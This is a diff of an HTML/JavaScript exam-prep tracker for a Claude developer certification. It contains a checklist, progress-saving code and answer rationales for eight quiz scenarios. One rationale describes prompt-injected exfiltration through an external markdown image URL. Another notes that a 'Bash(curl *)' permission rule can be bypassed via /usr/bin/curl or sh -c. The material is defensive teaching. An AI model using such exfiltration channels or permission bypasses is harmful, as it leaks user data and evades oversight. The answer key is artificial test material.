+            <tr><td><strong>5. Governance, Safety &amp; Risk</strong></td><td>16%</td><td>Guardrail placement without blocking legitimate use; injection surface mapping; compliance controls evidencing obligations; tracing bias to data, framing, or eval design.</td></tr>
+            <tr><td><strong>6. Stakeholder Communication &amp; Lifecycle</strong></td><td>7%</td><td>Restating <strong>unsupportable commitments</strong> (e.g., rewriting "guaranteed byte-identical deterministic output" into storing decision records: input, model ID, prompt version, output + schema validation &amp; measured repeatability); complete ADRs and handoff packages.</td></tr>
+            <tr><td><strong>7. Developer Productivity &amp; Enablement</strong></td><td>8%</td><td>Managed settings vs. managed <code>CLAUDE.md</code> vs. project config; six Claude Code permission modes; human ownership controls on AI-authored PRs.</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </section>
+
+    <!-- ================================================================== -->
+    <!-- FINAL PRE-EXAM READINESS CHECKLIST -->
+    <!-- ================================================================== -->
+    <section class="domain-section" id="pre-exam-checklist">
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">FINAL CHECK</span>
+          <span class="dossier-meta" id="checklist-counter">0 / 12 VERIFIED</span>
+        </div>
+      </div>
+      <h2 class="section-title">Pre-Exam Readiness Checklist</h2>
+      <p class="standfirst">Confirm each core competency before sitting the 120-minute exam. Selections persist with your study tracker.</p>
+
+      <div class="checklist-grid" id="checklist-container">
+        <label class="check-item"><input type="checkbox" data-chk="chk-1" onchange="toggleChecklistItem('chk-1', this)"><span>I can classify 429, 5xx, 400, HTTP 200 refusal, and max_tokens onto distinct handling paths.</span></label>
+        <label class="check-item"><input type="checkbox" data-chk="chk-2" onchange="toggleChecklistItem('chk-2', this)"><span>I can inspect headers to separate ITPM, RPM, and batch-cost constraints (knowing cache reads skip ITPM).</span></label>
+        <label class="check-item"><input type="checkbox" data-chk="chk-3" onchange="toggleChecklistItem('chk-3', this)"><span>I can design durable resumes using shared transcript stores, post-write checkpoints, and idempotency keys.</span></label>
+        <label class="check-item"><input type="checkbox" data-chk="chk-4" onchange="toggleChecklistItem('chk-4', this)"><span>I know when to apply context editing, compaction, memory (/memories), tool search, or subagent isolation.</span></label>
+        <label class="check-item"><input type="checkbox" data-chk="chk-5" onchange="toggleChecklistItem('chk-5', this)"><span>I can diagnose retrieval failures across chunking, query rewrite, hybrid+rerank, data filtering, and citations.</span></label>
+        <label class="check-item"><input type="checkbox" data-chk="chk-6" onchange="toggleChecklistItem('chk-6', this)"><span>I can instrument loops within ZDR limits (metadata-only OTel) and fix error-biased sampling rate distortion.</span></label>
+        <label class="check-item"><input type="checkbox" data-chk="chk-7" onchange="toggleChecklistItem('chk-7', this)"><span>I restore service via rollback first, then run repeated trials and turn incidents into evals + monitors.</span></label>
+        <label class="check-item"><input type="checkbox" data-chk="chk-8" onchange="toggleChecklistItem('chk-8', this)"><span>I calibrate LLM judges on per-class failure recall and chance-corrected agreement before gating releases.</span></label>
+        <label class="check-item"><input type="checkbox" data-chk="chk-9" onchange="toggleChecklistItem('chk-9', this)"><span>I separate TTFT from total latency and keep prefix order (tools → system → messages) cache-safe.</span></label>
+        <label class="check-item"><input type="checkbox" data-chk="chk-10" onchange="toggleChecklistItem('chk-10', this)"><span>I break the lethal trio deterministically (scoped creds, hooks, renderer allowlists, OIDC, unsetting static keys).</span></label>
+        <label class="check-item"><input type="checkbox" data-chk="chk-11" onchange="toggleChecklistItem('chk-11', this)"><span>I run parallel coding agents on worktrees with serialized hotspots, fresh-context shadow review, and code-owner gates.</span></label>
+        <label class="check-item"><input type="checkbox" data-chk="chk-12" onchange="toggleChecklistItem('chk-12', this)"><span>I enforce gateway routing and tool safety via managed settings + egress rules + dontAsk/disallowed_tools.</span></label>
+      </div>
+    </section>
+
+    <footer class="sources-footer">
+      <strong>Sources &amp; Grounding:</strong> Synthesized from the CCDV-P Exam Guide (v1.0, November 2026), CCDV-P &amp; CCAR-P Complete Study Guides and Cheat Sheets, Anthropic Developer Platform &amp; Claude Code documentation notes, and practice exam rationales across Domains 1–8. Independent study companion; not affiliated with or endorsed by Anthropic.
+    </footer>
+  </main>
+
+  <api-shim></api-shim>
+
+  <script>
+    const TOTAL_SUBTOPICS = 26;
+    const DOMAIN_SUBTOPICS = {
+      1: ['1-1', '1-2', '1-3', '1-4'],
+      2: ['2-1', '2-2', '2-3', '2-4', '2-5'],
+      3: ['3-1', '3-2', '3-3'],
+      4: ['4-1', '4-2'],
+      5: ['5-1', '5-2', '5-3'],
+      6: ['6-1', '6-2', '6-3'],
+      7: ['7-1', '7-2', '7-3'],
+      8: ['8-1', '8-2', '8-3']
+    };
+
+    const SCENARIO_EXPLANATIONS = {
+      d1: {
+        correct: `Correct. Returning compact findings with exact record/passage IDs preserves auditability while keeping the supervisor's context lean, and saving an idempotency key in the checkpoint before calling the dispatch API guarantees a crashed run never sends duplicate switching orders on resume.`,
+        wrong: `Not quite. Raising compaction limits or stuffing raw multi-page excerpts into memory doesn't solve supervisor bloat cleanly, and asking the model to infer prior dispatches from conversation history is unreliable compared to deterministic idempotency keys.`
+      },
+      d2: {
+        correct: `Correct. Input-token capacity is near zero while RPM and output headroom stay open, meaning ITPM is the binding constraint. Prompt caching removes repeated 30k-token reads from ITPM counting.`,
+        wrong: `Not quite. Rate limits apply at the organization level (multiple API keys don't multiply limits), and compliance explicitly requires the full manual in context rather than retrieved excerpts.`
+      },
+      d3: {
+        correct: `Correct. Storing a fixed-rate random sample with its sampling rate recorded (or reading always-on run counters) eliminates error-biased rate inflation, and recording/pricing each billed token category separately fixes the 30% blended-price error.`,
+        wrong: `Not quite. Static multipliers break whenever cache hit rates or input/output mixes shift, and dropping errors or biasing toward slow traces still distorts overall reliability measurements.`
+      },
+      d4: {
+        correct: `Correct. When a known-good prompt version exists and can be restored via config flag in seconds, mitigate harm first by rolling back, confirm recovery, communicate, and investigate root cause offline.`,
+        wrong: `Not quite. Keeping a broken prompt live or switching model tiers introduces unverified variables while leaving users exposed to the known regression.`
+      },
+      d5: {
+        correct: `Correct. With a 95% pass base rate, 94.3% overall agreement masks a 27% (8 of 30) catch rate on actual failures. Measure per-class recall and calibrate before granting gating authority.`,
+        wrong: `Not quite. Raising the cutoff to reject 5% overall does not ensure the judge fails the right 5%, and trusting imbalanced overall accuracy lets most defects ship.`
+      },
+      d6: {
+        correct: `Correct. Output generation dominates the 12-second latency. Requesting only the needed structured fields eliminates ~1,700 tokens of prose generation without truncating answers.`,
+        wrong: `Not quite. Streaming and caching target TTFT rather than output generation duration, and capping max_tokens at 300 bluntly cuts off needed JSON fields mid-response.`
+      },
+      d7: {
+        correct: `Correct. Data exfiltration happens when the browser loads the external markdown image URL. Restricting the renderer to first-party domains and stripping external URLs deterministically closes the outbound channel.`,
+        wrong: `Not quite. Prompt instructions are not enforceable boundaries against untrusted contract text, and weekly log audits detect leaks only after data has already left.`
+      },
+      d8: {
+        correct: `Correct. Managed settings enforce gateway routing on laptops while corporate network egress rules catch unmanaged CI runners; dontAsk with explicit allowed_tools and disallowed_tools: ["Bash"] enforces strict read-only triage.`,
+        wrong: `Not quite. bypassPermissions ignores allowed_tools, partial Bash(curl *) patterns are easily bypassed via /usr/bin/curl or sh -c, and monthly invoice audits only detect DLP bypasses after the fact.`
+      }
+    };
+
+    let appState = {
+      reviewed: {},
+      quizzes: {},
+      checklist: {}
+    };
+
+    function getActualSubtopicCount() {
+      let count = 0;
+      for (const d in DOMAIN_SUBTOPICS) {
+        count += DOMAIN_SUBTOPICS[d].length;
+      }
+      return count;
+    }
+
+    function renderState() {
+      const totalSubs = getActualSubtopicCount();
+      let reviewedCount = 0;
+
+      for (const dom in DOMAIN_SUBTOPICS) {
+        const list = DOMAIN_SUBTOPICS[dom];
+        let domDone = 0;
+        for (let i = 0; i < list.length; i++) {
+          const id = list[i];
+          const isDone = Boolean(appState.reviewed[id]);
+          if (isDone) {
+            reviewedCount++;
+            domDone++;
+          }
+          const card = document.getElementById(`sub-${id}`);
+          const btn = document.querySelector(`.review-toggle-btn[data-subid="${id}"]`);
+          if (card) {
+            card.classList.toggle('is-reviewed', isDone);
+          }
+          if (btn) {
+            btn.setAttribute('aria-pressed', isDone ? 'true' : 'false');
+            btn.textContent = isDone ? `Reviewed ✓` : `Mark reviewed`;
+          }
+        }
+        const domCounter = document.getElementById(`d${dom}-counter`);
+        if (domCounter) {
+          domCounter.textContent = `${domDone} / ${list.length} REVIEWED`;
+        }
+        const navBtn = document.getElementById(`nav-d${dom}`);
+        if (navBtn) {
+          navBtn.classList.toggle('is-done', domDone === list.length && Boolean(appState.quizzes[`d${dom}`] && appState.quizzes[`d${dom}`].correct));
+        }
+      }
+
+      let quizSolved = 0;
+      for (let d = 1; d <= 8; d++) {
+        const key = `d${d}`;
+        const saved = appState.quizzes[key];
+        const quizEl = document.getElementById(`quiz-${key}`);
+        const fbEl = document.getElementById(`fb-${key}`);
+        if (saved && quizEl && fbEl) {
+          if (saved.correct) quizSolved++;
+          const btns = quizEl.querySelectorAll('.option-btn');
+          for (let i = 0; i < btns.length; i++) {
+            btns[i].classList.remove('is-correct', 'is-wrong');
+            if (i === saved.selected) {
+              btns[i].classList.add(saved.correct ? 'is-correct' : 'is-wrong');
+            }
+          }
+          fbEl.className = `scenario-feedback is-visible ${saved.correct ? 'is-correct-fb' : 'is-wrong-fb'}`;
+          fbEl.textContent = saved.correct ? SCENARIO_EXPLANATIONS[key].correct : SCENARIO_EXPLANATIONS[key].wrong;
+        } else if (quizEl && fbEl) {
+          const btns = quizEl.querySelectorAll('.option-btn');
+          for (let i = 0; i < btns.length; i++) {
+            btns[i].classList.remove('is-correct', 'is-wrong');
+          }
+          fbEl.className = 'scenario-feedback';
+          fbEl.textContent = '';
+        }
+      }
+
+      let chkDone = 0;
+      for (let c = 1; c <= 12; c++) {
+        const id = `chk-${c}`;
+        const checked = Boolean(appState.checklist[id]);
+        if (checked) chkDone++;
+        const input = document.querySelector(`input[data-chk="${id}"]`);
+        if (input) {
+          input.checked = checked;
+          if (input.parentElement) {
+            input.parentElement.classList.toggle('is-checked', checked);
+          }
+        }
+      }
+      const chkCounter = document.getElementById('checklist-counter');
+      if (chkCounter) {
+        chkCounter.textContent = `${chkDone} / 12 VERIFIED`;
+      }
+
+      const pct = Math.round(((reviewedCount + quizSolved) / (totalSubs + 8)) * 100);
+      const summaryLabel = document.getElementById('progress-summary-label');
+      if (summaryLabel) {
+        summaryLabel.textContent = `${reviewedCount} / ${totalSubs} SUBTOPICS · ${quizSolved} / 8 CHECKS`;
+      }
+      const barFill = document.getElementById('overall-progress-fill');
+      if (barFill) {
+        barFill.style.width = `${pct}%`;
+      }
+      const barOuter = document.getElementById('overall-progress-bar');
+      if (barOuter) {
+        barOuter.setAttribute('aria-valuenow', String(pct));
+      }
+    }
+
+    async function persistState() {
+      try {
+        if (window.notebookAppApi && typeof window.notebookAppApi.setAppState === 'function') {
+          await window.notebookAppApi.setAppState(appState);
+        }
+      } catch (err) {
+        const msg = document.getElementById('cockpit-message');
+        if (msg) msg.textContent = `Could not save progress: ${err && err.message ? err.message : 'storage unavailable'}`;
+      }
+    }
+
+    function toggleSubtopicReview(subId) {
+      appState.reviewed[subId] = !appState.reviewed[subId];
+      renderState();
+      persistState();
+    }
+
+    function checkScenario(domainKey, optionIdx, isCorrect) {
+      appState.quizzes[domainKey] = {
+        selected: optionIdx,
+        correct: isCorrect
+      };
+      renderState();
+      persistState();
+    }
+
+    function toggleChecklistItem(chkId, checkboxEl) {
+      appState.checklist[chkId] = Boolean(checkboxEl && checkboxEl.checked);
+      renderState();
+      persistState();
+    }
+
+    function jumpToSection(sectionId) {
+      const target = document.getElementById(sectionId);
+      if (target) {
+        target.scrollIntoView({ behavior: 'smooth', block: 'start' });
+      }
+    }
+
+    function applyTopicFilter(rawQuery) {
+      const q = (rawQuery || '').trim().toLowerCase();
+      const cards = document.querySelectorAll('.subtopic-card');
+      let visibleCards = 0;
+
+      for (let i = 0; i < cards.length; i++) {
+        const card = cards[i];
+        const keywords = (card.getAttribute('data-keywords') || '').toLowerCase();
+        const text = (card.textContent || '').toLowerCase();
+        const matches = !q || keywords.indexOf(q) !== -1 || text.indexOf(q) !== -1;
+        card.classList.toggle('is-filtered-out', !matches);
+        if (matches) visibleCards++;
+      }
+
+      const domainSections = document.querySelectorAll('.domain-section[data-domain]');
+      for (let d = 0; d < domainSections.length; d++) {
+        const sec = domainSections[d];
+        const visibleInSec = sec.querySelectorAll('.subtopic-card:not(.is-filtered-out)').length;
+        sec.classList.toggle('is-filtered-out', Boolean(q) && visibleInSec === 0);
+      }
+
+      const ruleRows = document.querySelectorAll('#decision-rules-body tr');
+      let visibleRules = 0;
+      for (let r = 0; r < ruleRows.length; r++) {
+        const row = ruleRows[r];
+        const rText = ((row.getAttribute('data-rule') || '') + ' ' + (row.textContent || '')).toLowerCase();
+        const rMatch = !q || rText.indexOf(q) !== -1;
+        row.style.display = rMatch ? '' : 'none';
+        if (rMatch) visibleRules++;
+      }
+
+      const emptyMsg = document.getElementById('empty-filter-msg');
+      if (emptyMsg) {
+        emptyMsg.classList.toggle('is-visible', Boolean(q) && visibleCards === 0 && visibleRules === 0);
+      }
+    }
+
+    function resetStudyProgress(btn) {
+      if (!btn) return;
+      if (btn.dataset.armed !== 'true') {
+        btn.dataset.armed = 'true';
+        btn.classList.add('btn-danger-armed');
+        btn.textContent = `Click again to confirm reset`;
+        const msg = document.getElementById('cockpit-message');
+        if (msg) msg.textContent = `Confirm reset within this panel to clear all reviewed items and quiz checks.`;
+        return;
+      }
+      btn.dataset.armed = 'false';
+      btn.classList.remove('btn-danger-armed');
+      btn.textContent = `Reset Progress`;
+      appState = { reviewed: {}, quizzes: {}, checklist: {} };
+      renderState();
+      persistState();
+      const msg = document.getElementById('cockpit-message');
+      if (msg) msg.textContent = `Study progress cleared.`;
+    }
+
+    function exportStudyNotes() {
+      const totalSubs = getActualSubtopicCount();
+      const lines = [
+        `Claude Certified Developer - Professional (CCDV-P) Study Summary`,
+        `================================================================`,
+        ``
+      ];
+      let doneCount = 0;
+      for (const dom in DOMAIN_SUBTOPICS) {
+        lines.push(`Domain ${dom}:`);
+        const list = DOMAIN_SUBTOPICS[dom];
+        for (let i = 0; i < list.length; i++) {
+          const id = list[i];
+          const done = Boolean(appState.reviewed[id]);
+          if (done) doneCount++;
+          const titleEl = document.querySelector(`#sub-${id} .subtopic-title`);
+          const title = titleEl ? titleEl.textContent : id;
+          lines.push(`  [${done ? 'x' : ' '}] ${id} ${title}`);
+        }
+        const q = appState.quizzes[`d${dom}`];
+        lines.push(`  Scenario check: ${q ? (q.correct ? 'PASSED' : 'NEEDS REVIEW') : 'NOT ATTEMPTED'}`);
+        lines.push(``);
+      }
+      lines.push(`Summary: ${doneCount}/${totalSubs} subtopics reviewed.`);
+
+      if (window.notebookAppApi && typeof window.notebookAppApi.triggerFileDownload === 'function') {
+        window.notebookAppApi.triggerFileDownload({
+          content: lines.join('\n'),
+          contentType: 'text/plain',
+          encoding: 'UTF-8',
+          filename: 'ccdv-p-study-progress.txt'
+        });
+        const msg = document.getElementById('cockpit-message');
+        if (msg) msg.textContent = `Exported study progress to ccdv-p-study-progress.txt.`;
+      }
+    }
+
+    async function initApp() {
+      try {
+        if (window.notebookAppApi && typeof window.notebookAppApi.getAppState === 'function') {
+          const saved = await window.notebookAppApi.getAppState();
+          if (saved && typeof saved === 'object') {
+            appState = {
+              reviewed: saved.reviewed || {},
+              quizzes: saved.quizzes || {},
+              checklist: saved.checklist || {}
+            };
+          }
+        }
+      } catch (err) {
+        const msg = document.getElementById('cockpit-message');
+        if (msg) msg.textContent = `Starting fresh session.`;
+      }
+      renderState();
+      if (window.notebookAppApi && typeof window.notebookAppApi.notifyAppReady === 'function') {
+        window.notebookAppApi.notifyAppReady();
+      }
+    }
+
+    document.addEventListener('DOMContentLoaded', initApp);
+  </script>
+</body>
+</html>
